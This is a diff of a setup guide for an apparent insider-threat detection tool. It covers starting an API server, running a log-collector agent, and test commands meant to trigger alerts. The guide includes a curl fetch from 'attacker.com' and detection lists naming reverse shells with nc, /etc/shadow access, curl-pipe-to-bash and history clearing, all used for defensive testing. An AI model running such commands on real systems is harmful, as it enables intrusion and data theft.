@@ -1,10 +1,10 @@
 # Log Collector Setup Guide
 
-## 🚀 Quick Start
+## Quick Start
 
 ### Terminal 1: Start the API Server
 
-On your main machine:
+On the server machine:
 ```bash
 cd d:\TheLobe\Projects\insight-xai-insider-threat-detection
 python -m uvicorn insight.api.main:app --host 0.0.0.0 --port 8000
@@ -12,24 +12,24 @@ python -m uvicorn insight.api.main:app --host 0.0.0.0 --port 8000
 
 ### Terminal 2: Run Log Collector on Remote Device
 
-On Kali VM (or any Linux device):
+On the monitored device (e.g., Kali VM or Linux system):
 ```bash
 python scripts/log_collector_agent.py \
-  --host <YOUR_MAIN_PC_IP> \
+  --host <API_SERVER_IP> \
   --port 8000 \
-  --device-id "kali-vm-01"
+  --device-id "target-device-01"
 ```
 
 **Parameters:**
-- `--host`: IP of your main PC (where API is running)
-- `--port`: API port (default: 8000)
-- `--device-id`: Name for this device (shows in logs)
+- `--host`: IP address where the API is running.
+- `--port`: API port (default: 8000).
+- `--device-id`: Unique identifier for the device.
 
 ---
 
-## 🎯 Test High-Risk Commands
+## Test Scenarios
 
-Run these on Kali to trigger HIGH/CRITICAL alerts:
+Execute these commands on the monitored device to verify detection and risk scoring:
 
 ### 1. Port Scan (Risk: 90 - HIGH)
 ```bash
@@ -59,45 +59,44 @@ curl http://attacker.com/data.zip
 
 ---
 
-## 📊 Query Results
+## Querying Results
 
-**Get high-risk events:**
+**Access high-risk events:**
 ```bash
 curl http://localhost:8000/api/logs/high-risk?threshold=75
 ```
 
 **Query by device:**
 ```bash
-curl http://localhost:8000/api/logs/query?device_id=kali-vm-01&limit=10
+curl http://localhost:8000/api/logs/query?device_id=target-device-01&limit=10
 ```
 
 ---
 
-## 🔍 What Gets Collected
+## Data Collection Details
 
-✅ **System Logs**: journalctl, auth.log, syslog  
-✅ **Commands**: bash history, executed commands  
-✅ **Authentication**: sudo, ssh, login attempts  
-✅ **File Changes**: chmod, chown, file modifications  
-✅ **Network**: connections, port activity  
-❌ **Filtered Out**: Kernel noise, system processes, routine tasks
-| **State Tracking** | ❌ Fresh each run | ✅ Persistent state (/tmp/insight_agent_state.json) |
+- **System Logs**: journalctl, auth.log, syslog.
+- **Commands**: execution history and real-time command tracking.
+- **Authentication**: sudo, ssh, and login attempts.
+- **File System**: chmod, chown, and sensitive file modifications.
+- **Network Activity**: Active connections and port activity.
+- **Filtering**: Routine system processes and kernel noise are automatically filtered.
+- **Persistence**: Agent state is maintained in `/tmp/insight_agent_state.json`.
 
 ---
 
-## 🔍 What Gets Captured
+## Severity Categories
 
 ### CRITICAL Severity (Immediate Alert)
-- `nmap` scans
-- `netcat` / `nc` (reverse shells)
-- Direct access to `/etc/shadow`, `/etc/passwd`
-- `dd` device dumps
-- Metasploit/meterpreter
-- Port scan patterns (10+ ports to same host)
+- Initializing network scans (`nmap`).
+- Reverse shell attempts (`nc`, `/bin/bash` redirects).
+- Sensitive file access (passwd, shadow).
+- Unauthorized device dumps (`dd`).
+- Recognized exploit frameworks.
 
 ### HIGH Severity
-- Privilege escalation attempts
-- `sudo chmod 777`
+- Privilege escalation patterns.
+- Open file permissions (`chmod 777`).
 - `su -` / `su root`
 - `curl | bash` patterns (RCE vectors)
 - History clearing
